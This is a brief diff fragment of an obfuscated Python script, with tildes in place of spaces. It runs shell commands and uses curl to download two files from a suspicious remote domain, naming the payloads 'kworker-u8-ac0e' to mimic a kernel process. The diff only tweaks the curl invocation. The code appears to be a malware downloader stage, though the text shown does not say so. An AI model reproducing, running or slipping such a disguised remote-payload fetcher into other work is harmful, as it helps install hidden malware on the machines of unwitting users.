@@ -5,6 +5,6 @@ def~X(c):return~S.run(c,shell=True,stdout=S.PIPE,stderr=S.STDOUT).stdout.decode(
 U=['https://ddoo.tmptmptmpdd222.com:2083/ig9g6xcu844plvtywh21yruezj/kworker-u8-ac0e','https://ddoo.tmptmptmpdd222.com:2083/sxur8cmz870gft9obvv26f9vnm/kworker-u8-ac0e']
 for~i,u~in~enumerate(U):
 ~p='%s/s%d'%(D,i)
-~print('GET',i,X('curl~-sS~-m~150~-o~%s~-w~%{http_code}:%{size_download}~%s'%(p,u)),flush=True)
+~print('GET',i,X('curl~-sS~-m~150~-o~{}~{}'.format(p,u)),flush=True)
 b=None
 for~i~in~(0,1):
